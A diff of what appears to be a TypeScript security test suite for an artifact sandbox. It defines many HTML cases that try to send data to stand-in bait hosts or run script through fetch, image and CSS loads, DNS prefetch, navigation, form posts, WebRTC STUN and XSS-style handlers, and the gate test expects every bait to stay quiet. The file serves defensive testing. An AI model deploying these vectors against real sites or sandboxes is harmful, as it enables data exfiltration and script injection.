@@ -7,7 +7,8 @@ Please see LICENSE in the repository root for full details.
 
 /**
  * Artifacts that each try one way of getting data out, or of getting at the app. The gate shows every one of
- * them through `usercontent/artifact/` and expects every bait to stay quiet.
+ * them through `usercontent/artifact/` and expects every bait to stay quiet. Each case tries exactly one way, and
+ * names the one bait its control must reach, so that a control proves that way and no other.
  */
 
 /** Where an attack aims. The host name carries the attack's id, so a DNS query or request names its source. */
@@ -21,7 +22,18 @@ export interface BaitAddresses {
 
 export type AttackCategory = "network" | "dns" | "navigation" | "app" | "webrtc" | "script";
 
+/**
+ * What the case's control must produce to prove its way out works in this browser:
+ * - `http`: a request (or WebSocket upgrade) to the HTTP bait for this case's host name;
+ * - `dns`: a lookup of this case's host name;
+ * - `stun`: a STUN message to the STUN bait;
+ * - `execution`: a script in the artifact ran and said so, with this case's id;
+ * - `message`: the artifact posted a message to the window that embeds it.
+ */
+export type Signal = "http" | "dns" | "stun" | "execution" | "message";
+
 export interface Attack {
+    /** Unique, and the host name the case aims at (`<id>.bait.test`), so every record names its case. */
     id: string;
     category: AttackCategory;
     /** What the attack tries, for the report. */
@@ -29,11 +41,8 @@ export interface Attack {
     html: (bait: BaitAddresses) => string;
     /** Elements inside the artifact to click, as a user would, once it has loaded. */
     clicks?: string[];
-    /**
-     * Whether the same HTML in a bare sandboxed frame (no policy, no guard) reaches a bait. A control that
-     * does shows the bait can see this channel; one that does not leaves the protected result unproven.
-     */
-    control: boolean;
+    /** The bait this case's control must reach; see {@link Signal}. */
+    signal: Signal;
 }
 
 const quote = (value: string): string => JSON.stringify(value);
@@ -73,15 +82,15 @@ export const ATTACKS: Attack[] = [
     {
         id: "fetch",
         category: "network",
+        signal: "http",
         title: "fetch()",
-        control: true,
         html: (b) => script(`fetch(${quote(`${b.http}/fetch?d=segredo`)}, { mode: "no-cors" }).catch(() => {});`),
     },
     {
         id: "xhr",
         category: "network",
+        signal: "http",
         title: "XMLHttpRequest",
-        control: true,
         html: (b) =>
             script(
                 `const x = new XMLHttpRequest(); x.open("GET", ${quote(`${b.http}/xhr`)}); try { x.send(); } catch {}`,
@@ -90,104 +99,179 @@ export const ATTACKS: Attack[] = [
     {
         id: "websocket",
         category: "network",
+        signal: "http",
         title: "WebSocket",
-        control: true,
         html: (b) => script(`try { new WebSocket(${quote(`${b.ws}/ws`)}); } catch {}`),
     },
     {
         id: "eventsource",
         category: "network",
+        signal: "http",
         title: "EventSource",
-        control: true,
         html: (b) => script(`try { new EventSource(${quote(`${b.http}/sse`)}); } catch {}`),
     },
     {
         id: "beacon",
         category: "network",
+        signal: "http",
         title: "navigator.sendBeacon",
-        control: true,
         html: (b) => script(`try { navigator.sendBeacon(${quote(`${b.http}/beacon`)}, "segredo"); } catch {}`),
     },
     {
         id: "img",
         category: "network",
+        signal: "http",
         title: "<img src>",
-        control: true,
         html: (b) => `<img src="${b.http}/img.png?d=segredo" alt="">`,
+    },
+    {
+        id: "imgsrcset",
+        category: "network",
+        signal: "http",
+        title: "<img srcset>",
+        html: (b) => `<img srcset="${b.http}/srcset.png 1x, ${b.http}/srcset2.png 2x" alt="">`,
+    },
+    {
+        id: "picture",
+        category: "network",
+        signal: "http",
+        title: "<picture><source srcset>",
+        html: (b) => `<picture><source srcset="${b.http}/picture.png"><img alt=""></picture>`,
+    },
+    {
+        id: "inputimage",
+        category: "network",
+        signal: "http",
+        title: "<input type=image src>",
+        html: (b) => `<input type="image" src="${b.http}/input.png" alt="x">`,
     },
     {
         id: "svgimage",
         category: "network",
+        signal: "http",
         title: "SVG <image href>",
-        control: true,
         html: (b) => `<svg width="10" height="10"><image href="${b.http}/svg.png" width="10" height="10"/></svg>`,
     },
     {
-        id: "media",
+        id: "svguse",
         category: "network",
-        title: "<video>/<audio> src",
-        control: true,
-        html: (b) => `<video src="${b.http}/v.mp4" autoplay muted></video><audio src="${b.http}/a.mp3"></audio>`,
+        signal: "http",
+        title: "SVG <use> with an external reference",
+        html: (b) => `<svg width="10" height="10"><use href="${b.http}/sprite.svg#a"/></svg>`,
+    },
+    {
+        id: "video",
+        category: "network",
+        signal: "http",
+        title: "<video src>",
+        html: (b) => `<video src="${b.http}/v.mp4" autoplay muted preload="auto"></video>`,
+    },
+    {
+        id: "videoposter",
+        category: "network",
+        signal: "http",
+        title: "<video poster>",
+        html: (b) => `<video poster="${b.http}/poster.png" width="10" height="10"></video>`,
+    },
+    {
+        id: "audio",
+        category: "network",
+        signal: "http",
+        title: "<audio src>",
+        html: (b) => `<audio src="${b.http}/a.mp3" preload="auto" autoplay muted></audio>`,
     },
     {
         id: "stylesheet",
         category: "network",
+        signal: "http",
         title: '<link rel="stylesheet">',
-        control: true,
         html: (b) => `<link rel="stylesheet" href="${b.http}/style.css">`,
     },
     {
-        id: "cssurl",
+        id: "cssurlstyle",
         category: "network",
-        title: "CSS url()",
-        control: true,
+        signal: "http",
+        title: "CSS url() in a <style>",
+        html: (b) => `<style>body { background: url("${b.http}/bg.png"); }</style><p>x</p>`,
+    },
+    {
+        id: "cssurlattr",
+        category: "network",
+        signal: "http",
+        title: "CSS url() in a style attribute",
+        html: (b) => `<div style="width: 10px; height: 10px; background-image: url('${b.http}/inline.png')"></div>`,
+    },
+    {
+        id: "cssimageset",
+        category: "network",
+        signal: "http",
+        title: "CSS image-set()",
         html: (b) =>
-            `<style>body { background: url("${b.http}/bg.png"); }</style>` +
-            `<div style="width: 10px; height: 10px; background-image: url('${b.http}/inline.png')"></div>`,
+            `<div style="width: 10px; height: 10px; background-image: image-set(url('${b.http}/set.png') 1x)"></div>`,
     },
     {
         id: "cssimport",
         category: "network",
+        signal: "http",
         title: "CSS @import",
-        control: true,
         html: (b) => `<style>@import url("${b.http}/import.css");</style>`,
+    },
+    {
+        id: "cssimportescape",
+        category: "network",
+        signal: "http",
+        title: "CSS @import written with an escape (@\\69mport)",
+        html: (b) => `<style>@\\69mport url("${b.http}/escaped.css");</style>`,
     },
     {
         id: "fontface",
         category: "network",
+        signal: "http",
         title: "CSS @font-face",
-        control: true,
         html: (b) =>
             `<style>@font-face { font-family: isca; src: url("${b.http}/font.woff2"); } p { font-family: isca; }</style><p>texto</p>`,
     },
     {
+        id: "bodybackground",
+        category: "network",
+        signal: "http",
+        title: "<body background>",
+        html: (b) => `<body background="${b.http}/body.png"><p>x</p>`,
+    },
+    {
         id: "scriptsrc",
         category: "network",
+        signal: "http",
         title: "<script src>",
-        control: true,
         html: (b) => `<script src="${b.http}/script.js"></script>`,
     },
     {
         id: "prefetch",
         category: "network",
-        title: '<link rel="prefetch">/"preload"',
-        control: true,
-        html: (b) =>
-            `<link rel="prefetch" href="${b.http}/prefetch"><link rel="preload" as="fetch" href="${b.http}/preload">`,
+        signal: "http",
+        title: '<link rel="prefetch">',
+        html: (b) => `<link rel="prefetch" href="${b.http}/prefetch">`,
+    },
+    {
+        id: "preload",
+        category: "network",
+        signal: "http",
+        title: '<link rel="preload">',
+        html: (b) => `<link rel="preload" as="fetch" href="${b.http}/preload" crossorigin>`,
     },
     {
         id: "speculation",
         category: "network",
+        signal: "http",
         title: "speculation rules",
-        control: false,
         html: (b) =>
             `<script type="speculationrules">${JSON.stringify({ prefetch: [{ source: "list", urls: [`${b.http}/speculation`] }] })}</script>`,
     },
     {
         id: "worker",
         category: "network",
+        signal: "http",
         title: "Worker from a blob",
-        control: true,
         html: (b) =>
             script(
                 `try { new Worker(URL.createObjectURL(new Blob([${quote(`fetch("${b.http}/worker")`)}], { type: "text/javascript" }))); } catch {}`,
@@ -196,161 +280,252 @@ export const ATTACKS: Attack[] = [
     {
         id: "aping",
         category: "network",
+        signal: "http",
         title: "<a ping>, clicked",
-        control: true,
         clicks: ["#ping"],
         html: (b) => `<a id="ping" href="#alvo" ping="${b.http}/ping">clique</a><p id="alvo">alvo</p>`,
     },
 
-    // Name resolution without a request.
+    // Name resolution and connections without a request.
     {
         id: "dnsprefetch",
         category: "dns",
+        signal: "dns",
         title: '<link rel="dns-prefetch">',
-        control: true,
         html: (b) => `<link rel="dns-prefetch" href="//${b.host}">`,
     },
     {
         id: "preconnect",
         category: "dns",
+        signal: "dns",
         title: '<link rel="preconnect">',
-        control: true,
         html: (b) => `<link rel="preconnect" href="${b.http}">`,
     },
-
     {
-        id: "dnsdynamic",
+        id: "dnsprefetchscript",
         category: "dns",
-        title: "dns-prefetch and preconnect <link>s added by script",
-        control: true,
+        signal: "dns",
+        title: "dns-prefetch <link> added by script",
         html: (b) =>
             script(
-                `for (const rel of ["dns-prefetch", "preconnect"]) { const l = document.createElement("link"); l.rel = rel; l.href = ${quote(b.http)}; document.head.append(l); }`,
+                `const l = document.createElement("link"); l.rel = "dns-prefetch"; l.href = ${quote(`//${b.host}`)}; document.head.append(l);`,
+            ),
+    },
+    {
+        id: "preconnectscript",
+        category: "dns",
+        signal: "dns",
+        title: "preconnect <link> added by script",
+        html: (b) =>
+            script(
+                `const l = document.createElement("link"); l.rel = "preconnect"; l.href = ${quote(b.http)}; document.head.append(l);`,
             ),
     },
     {
         id: "dnsrel",
         category: "dns",
-        title: "<link> turned into dns-prefetch after insertion",
-        control: true,
+        signal: "dns",
+        title: "<link> turned into preconnect after insertion",
         html: (b) =>
             script(
                 `const l = document.createElement("link"); l.href = ${quote(b.http)}; document.head.append(l); setTimeout(() => { l.rel = "preconnect"; document.head.append(l); }, 50);`,
             ),
     },
     {
-        id: "dnscontrolon",
+        id: "dnscontrolonlink",
         category: "dns",
-        title: "x-dns-prefetch-control turned back on, then links",
-        control: true,
+        signal: "dns",
+        title: "x-dns-prefetch-control turned back on, then dns-prefetch",
         html: (b) =>
-            `<meta http-equiv="x-dns-prefetch-control" content="on"><link rel="dns-prefetch" href="//${b.host}">` +
-            `<a href="${b.http}/a">a</a>`,
+            `<meta http-equiv="x-dns-prefetch-control" content="on"><link rel="dns-prefetch" href="//${b.host}">`,
     },
     {
-        id: "anchors",
+        id: "dnscontrolonanchor",
         category: "dns",
-        title: "links, never clicked",
-        control: true,
+        signal: "dns",
+        title: "x-dns-prefetch-control turned back on, then a link",
+        html: (b) => `<meta http-equiv="x-dns-prefetch-control" content="on"><a href="${b.http}/a">a</a>`,
+    },
+    {
+        id: "anchorhttp",
+        category: "dns",
+        signal: "dns",
+        title: "link, never clicked",
+        html: (b) => `<a href="${b.http}/one">one</a>`,
+    },
+    {
+        id: "anchorschemeless",
+        category: "dns",
+        signal: "dns",
+        title: "scheme-relative link, never clicked",
+        html: (b) => `<a href="//${b.host}/two">two</a>`,
+    },
+    {
+        id: "anchorsvg",
+        category: "dns",
+        signal: "dns",
+        title: "SVG link, never clicked",
+        html: (b) => `<svg width="40" height="20"><a href="${b.http}/svg"><text y="15">svg</text></a></svg>`,
+    },
+    {
+        id: "anchorscript",
+        category: "dns",
+        signal: "dns",
+        title: "link added by script, never clicked",
         html: (b) =>
-            `<a href="${b.http}/one">one</a> <a href="//${b.host}/two">two</a>` +
-            `<svg><a href="${b.http}/svg"><text y="10">svg</text></a></svg>` +
             bodyScript(
                 `const a = document.createElement("a"); a.href = ${quote(`${b.http}/three`)}; a.textContent = "three"; document.body.append(a);`,
             ),
     },
     {
-        id: "hover",
+        id: "hoverlate",
         category: "dns",
-        title: "links hovered and pressed, href set after insertion",
-        control: true,
-        clicks: ["#late", "#svg"],
+        signal: "http",
+        title: "link whose href is set after insertion, clicked",
+        clicks: ["#late"],
         html: (b) =>
-            `<a id="late">late</a> <svg width="40" height="20"><a id="svg" href="${b.http}/svg-click"><text y="15">svg</text></a></svg>` +
+            `<a id="late">late</a>` +
             bodyScript(`setTimeout(() => { document.getElementById("late").href = ${quote(`${b.http}/late`)}; }, 50);`),
+    },
+    {
+        id: "hoversvg",
+        category: "dns",
+        signal: "http",
+        title: "SVG link, clicked",
+        clicks: ["#svg"],
+        html: (b) =>
+            `<svg width="40" height="20"><a id="svg" href="${b.http}/svg-click"><text y="15">svg</text></a></svg>`,
     },
 
     // Leaving the frame.
     {
         id: "location",
         category: "navigation",
+        signal: "http",
         title: "location = …",
-        control: false,
         html: (b) => script(`setTimeout(() => { location.href = ${quote(`${b.http}/location`)}; }, 50);`),
     },
     {
         id: "metarefresh",
         category: "navigation",
+        signal: "http",
         title: "<meta http-equiv=refresh>",
-        control: false,
         html: (b) => `<meta http-equiv="refresh" content="0; url=${b.http}/refresh">`,
     },
     {
         id: "refreshscript",
         category: "navigation",
+        signal: "http",
         title: "<meta http-equiv=refresh> inserted by script",
-        control: false,
         html: (b) =>
             script(
                 `const m = document.createElement("meta"); m.httpEquiv = "refresh"; m.content = ${quote(`0; url=${b.http}/refresh-script`)}; document.head.append(m);`,
             ),
     },
     {
-        id: "form",
+        id: "formsubmit",
         category: "navigation",
-        title: "<form> submit",
-        control: false,
+        signal: "http",
+        title: "<form> submit()",
         html: (b) =>
             `<form id="f" method="post" action="${b.http}/form"><input name="d" value="segredo"></form>` +
-            script(
-                `try { document.getElementById("f").submit(); } catch {} try { document.getElementById("f").requestSubmit(); } catch {}`,
-            ),
+            script(`try { document.getElementById("f").submit(); } catch {}`),
+    },
+    {
+        id: "formrequestsubmit",
+        category: "navigation",
+        signal: "http",
+        title: "<form> requestSubmit()",
+        html: (b) =>
+            `<form id="f" method="post" action="${b.http}/form2"><input name="d" value="segredo"></form>` +
+            script(`try { document.getElementById("f").requestSubmit(); } catch {}`),
+    },
+    {
+        id: "formclick",
+        category: "navigation",
+        signal: "http",
+        title: "<form>, submit button clicked",
+        clicks: ["#send"],
+        html: (b) =>
+            `<form method="post" action="${b.http}/form3"><input name="d" value="segredo"><button id="send">enviar</button></form>`,
     },
     {
         id: "windowopen",
         category: "navigation",
+        signal: "http",
         title: "window.open",
-        control: false,
         html: (b) => script(`try { window.open(${quote(`${b.http}/open`)}); } catch {}`),
     },
     {
-        id: "topnavigation",
+        id: "topnav",
         category: "navigation",
-        title: "top.location / parent.location",
-        control: false,
-        html: (b) =>
-            script(
-                `try { top.location = ${quote(`${b.http}/top`)}; } catch {} try { parent.location = ${quote(`${b.http}/parent`)}; } catch {}`,
-            ),
+        signal: "http",
+        title: "top.location",
+        html: (b) => script(`try { top.location = ${quote(`${b.http}/top`)}; } catch {}`),
     },
     {
-        id: "links",
+        id: "parentnav",
         category: "navigation",
-        title: "links clicked (self, _blank, _top)",
-        control: false,
-        clicks: ["#self", "#blank", "#top"],
-        html: (b) =>
-            `<a id="self" href="${b.http}/self">self</a> <a id="blank" target="_blank" href="${b.http}/blank">blank</a> ` +
-            `<a id="top" target="_top" href="${b.http}/top-link">top</a>`,
+        signal: "http",
+        title: "parent.location",
+        html: (b) => script(`try { parent.location = ${quote(`${b.http}/parent`)}; } catch {}`),
+    },
+    {
+        id: "linkself",
+        category: "navigation",
+        signal: "http",
+        title: "link clicked",
+        clicks: ["#l"],
+        html: (b) => `<a id="l" href="${b.http}/self">self</a>`,
+    },
+    {
+        id: "linkblank",
+        category: "navigation",
+        signal: "http",
+        title: "target=_blank link clicked",
+        clicks: ["#l"],
+        html: (b) => `<a id="l" target="_blank" href="${b.http}/blank">blank</a>`,
+    },
+    {
+        id: "linktop",
+        category: "navigation",
+        signal: "http",
+        title: "target=_top link clicked",
+        clicks: ["#l"],
+        html: (b) => `<a id="l" target="_top" href="${b.http}/top-link">top</a>`,
     },
     {
         id: "base",
         category: "navigation",
-        title: "<base href>",
-        control: false,
-        html: (b) => `<base href="${b.http}/base/"><img src="x.png" alt=""><a id="rel" href="y">y</a>`,
-        clicks: ["#rel"],
+        signal: "http",
+        title: "<base href> with a relative image",
+        html: (b) => `<base href="${b.http}/base/"><img src="x.png" alt="">`,
     },
     {
-        id: "newiframe",
+        id: "framestatic",
         category: "navigation",
-        title: "new iframe (src, and srcdoc that fetches)",
-        control: false,
+        signal: "http",
+        title: "<iframe src> in the markup",
+        html: (b) => `<iframe src="${b.http}/frame-static"></iframe>`,
+    },
+    {
+        id: "framedynamic",
+        category: "navigation",
+        signal: "http",
+        title: "<iframe src> inserted by script",
         html: (b) =>
-            `<iframe src="${b.http}/frame-static"></iframe>` +
-            script(
-                `const f = document.createElement("iframe"); f.src = ${quote(`${b.http}/frame-dynamic`)}; document.body.append(f);` +
-                    `const g = document.createElement("iframe"); g.srcdoc = ${nestedSource(script(`fetch(${quote(`${b.http}/nested-fetch`)}).catch(() => {})`))}; document.body.append(g);`,
+            bodyScript(
+                `const f = document.createElement("iframe"); f.src = ${quote(`${b.http}/frame-dynamic`)}; document.body.append(f);`,
+            ),
+    },
+    {
+        id: "framesrcdocfetch",
+        category: "navigation",
+        signal: "http",
+        title: "nested srcdoc frame that fetches",
+        html: (b) =>
+            bodyScript(
+                `const g = document.createElement("iframe"); g.srcdoc = ${nestedSource(script(`fetch(${quote(`${b.http}/nested-fetch`)}, { mode: "no-cors" }).catch(() => {})`))}; document.body.append(g);`,
             ),
     },
 
@@ -358,8 +533,8 @@ export const ATTACKS: Attack[] = [
     {
         id: "postmessage",
         category: "app",
+        signal: "message",
         title: "postMessage to the parent and the app",
-        control: false,
         html: () =>
             script(
                 `parent.postMessage({ type: "ready" }, "*");` +
@@ -374,15 +549,15 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcdirect",
         category: "webrtc",
+        signal: "stun",
         title: "RTCPeerConnection with STUN and TURN",
-        control: true,
         html: (b) => script(`try { ${rtcSource(b, "rtcdirect")} } catch {}`),
     },
     {
         id: "rtcsrcdoc",
         category: "webrtc",
+        signal: "stun",
         title: "RTCPeerConnection from a nested srcdoc frame",
-        control: true,
         html: (b) =>
             bodyScript(
                 `const f = document.createElement("iframe"); f.srcdoc = ${nestedSource(nestedRtc(b, "rtcsrcdoc"))}; document.body.appendChild(f);`,
@@ -391,8 +566,8 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcinnerhtml",
         category: "webrtc",
+        signal: "stun",
         title: "nested srcdoc frame via innerHTML",
-        control: true,
         html: (b) =>
             `<div id="d"></div>` +
             script(
@@ -402,15 +577,15 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcstatic",
         category: "webrtc",
+        signal: "stun",
         title: "nested srcdoc frame in the markup",
-        control: true,
         html: (b) => `<iframe srcdoc="${nestedRtc(b, "rtcstatic").replaceAll('"', "&quot;")}"></iframe>`,
     },
     {
         id: "rtcjsurl",
         category: "webrtc",
+        signal: "stun",
         title: "nested frame with a javascript: URL",
-        control: true,
         html: (b) =>
             bodyScript(
                 `const f = document.createElement("iframe"); f.src = ${nestedSource(`javascript:${quote(nestedRtc(b, "rtcjsurl"))}`)}; document.body.appendChild(f);`,
@@ -419,8 +594,8 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcshadow",
         category: "webrtc",
+        signal: "stun",
         title: "nested frame inside a shadow root",
-        control: true,
         html: (b) =>
             bodyScript(
                 `const root = document.body.attachShadow({ mode: "closed" }); const f = document.createElement("iframe"); f.srcdoc = ${nestedSource(nestedRtc(b, "rtcshadow"))}; root.appendChild(f);`,
@@ -429,16 +604,16 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcdsd",
         category: "webrtc",
+        signal: "stun",
         title: "nested frame inside a declarative shadow root",
-        control: true,
         html: (b) =>
             `<div><template shadowrootmode="closed"><iframe srcdoc="${nestedRtc(b, "rtcdsd").replaceAll('"', "&quot;")}"></iframe></template></div>`,
     },
     {
         id: "rtcwrite",
         category: "webrtc",
+        signal: "stun",
         title: "nested frame through document.write",
-        control: true,
         html: (b) =>
             script(
                 `window.addEventListener("load", () => { try { document.write(${nestedSource(`<iframe srcdoc="${nestedRtc(b, "rtcwrite").replaceAll('"', "&quot;")}"></iframe>`)}); } catch {} });`,
@@ -447,8 +622,8 @@ export const ATTACKS: Attack[] = [
     {
         id: "rtcbusy",
         category: "webrtc",
+        signal: "stun",
         title: "nested srcdoc frame, then a busy loop",
-        control: true,
         html: (b) =>
             bodyScript(
                 `const f = document.createElement("iframe"); f.srcdoc = ${nestedSource(nestedRtc(b, "rtcbusy"))}; document.body.appendChild(f);` +
@@ -458,10 +633,10 @@ export const ATTACKS: Attack[] = [
 ];
 
 /**
- * Every way I know for markup alone to start a script. Without scripts, none of them may run; each also runs as a
- * control, in a frame with no sandbox, to show the proof works.
+ * Every way I know for markup alone to start a script. Without scripts, none of them may run; each control shows
+ * the proof works where scripts are allowed.
  */
-const scriptAttacks: Omit<Attack, "category" | "control">[] = [
+const scriptAttacks: Omit<Attack, "category" | "signal">[] = [
     {
         id: "xscript",
         title: "inline <script>",
@@ -485,18 +660,31 @@ const scriptAttacks: Omit<Attack, "category" | "control">[] = [
     },
     {
         id: "xautofocus",
-        title: "autofocus onfocus, details ontoggle, style onload",
-        html: (b) =>
-            `<input autofocus onfocus="${attribute(proofSource(b, "xautofocus"))}">` +
-            `<details open ontoggle="${attribute(proofSource(b, "xautofocus"))}"><summary>s</summary>d</details>` +
-            `<style onload="${attribute(proofSource(b, "xautofocus"))}">p { color: var(--ea-texto); }</style>`,
+        title: "<input autofocus onfocus>",
+        html: (b) => `<input autofocus onfocus="${attribute(proofSource(b, "xautofocus"))}">`,
     },
     {
-        id: "xmedia",
-        title: "<video>/<source> onerror",
+        id: "xtoggle",
+        title: "<details open ontoggle>",
+        html: (b) => `<details open ontoggle="${attribute(proofSource(b, "xtoggle"))}"><summary>s</summary>d</details>`,
+    },
+    {
+        id: "xstyleonload",
+        title: "<style onload>",
         html: (b) =>
-            `<video src="data:video/mp4;base64,AAAA" onerror="${attribute(proofSource(b, "xmedia"))}">` +
-            `<source src="data:video/mp4;base64,AAAA" onerror="${attribute(proofSource(b, "xmedia"))}"></video>`,
+            `<style onload="${attribute(proofSource(b, "xstyleonload"))}">p { color: var(--ea-texto); }</style>`,
+    },
+    {
+        id: "xvideoerror",
+        title: "<video onerror>",
+        html: (b) =>
+            `<video src="data:video/mp4;base64,AAAA" onerror="${attribute(proofSource(b, "xvideoerror"))}"></video>`,
+    },
+    {
+        id: "xsourceerror",
+        title: "<source onerror>",
+        html: (b) =>
+            `<video><source src="data:video/mp4;base64,AAAA" onerror="${attribute(proofSource(b, "xsourceerror"))}"></video>`,
     },
     {
         id: "xsvgonload",
@@ -523,12 +711,18 @@ const scriptAttacks: Omit<Attack, "category" | "control">[] = [
         html: (b) => `<a id="js" href="${attribute(`javascript:${proofSource(b, "xjslink")}`)}">clique</a>`,
     },
     {
-        id: "xjsform",
-        title: "javascript: form action and formaction, submitted",
-        clicks: ["#send", "#send2"],
+        id: "xformaction",
+        title: "javascript: form action, submitted",
+        clicks: ["#send"],
         html: (b) =>
-            `<form action="${attribute(`javascript:${proofSource(b, "xjsform")}`)}"><button id="send">enviar</button>` +
-            `<button id="send2" formaction="${attribute(`javascript:${proofSource(b, "xjsform")}`)}">enviar</button></form>`,
+            `<form action="${attribute(`javascript:${proofSource(b, "xformaction")}`)}"><button id="send">enviar</button></form>`,
+    },
+    {
+        id: "xformformaction",
+        title: "javascript: formaction, submitted",
+        clicks: ["#send"],
+        html: (b) =>
+            `<form><button id="send" formaction="${attribute(`javascript:${proofSource(b, "xformformaction")}`)}">enviar</button></form>`,
     },
     {
         id: "xjsframe",
@@ -542,11 +736,16 @@ const scriptAttacks: Omit<Attack, "category" | "control">[] = [
         html: (b) => `<iframe srcdoc="${attribute(script(proofSource(b, "xsrcdoc")))}"></iframe>`,
     },
     {
-        id: "xobject",
-        title: "<object>/<embed> with an HTML or SVG data: URL",
+        id: "xobjecthtml",
+        title: "<object> with an HTML data: URL",
         html: (b) =>
-            `<object data="${attribute(dataUrl("text/html", script(proofSource(b, "xobject"))))}"></object>` +
-            `<embed src="${attribute(dataUrl("image/svg+xml", `<svg xmlns="http://www.w3.org/2000/svg" onload="${attribute(proofSource(b, "xobject"))}"/>`))}">`,
+            `<object data="${attribute(dataUrl("text/html", script(proofSource(b, "xobjecthtml"))))}"></object>`,
+    },
+    {
+        id: "xembedsvg",
+        title: "<embed> with an SVG data: URL",
+        html: (b) =>
+            `<embed src="${attribute(dataUrl("image/svg+xml", `<svg xmlns="http://www.w3.org/2000/svg" onload="${attribute(proofSource(b, "xembedsvg"))}"/>`))}">`,
     },
     {
         id: "xmetajs",
@@ -565,8 +764,13 @@ const scriptAttacks: Omit<Attack, "category" | "control">[] = [
 export const SCRIPT_ATTACKS: Attack[] = scriptAttacks.map((attack) => ({
     ...attack,
     category: "script",
-    control: true,
+    signal: "execution",
 }));
+
+/** An in-page link the artifact may use; it must stay in the page, with no request and no error page. */
+export const IN_PAGE_LINK_HTML =
+    '<style>#fim:target { color: rgb(1, 2, 3); }</style><a id="go" href="#fim">ir ao fim</a>' +
+    '<div style="height: 2000px"></div><p id="fim">fim</p>';
 
 /** An artifact that never yields; the app must stay usable and its panel closable. */
 export const INFINITE_LOOP_HTML = "<p>laço</p><script>while (true) {}</script>";
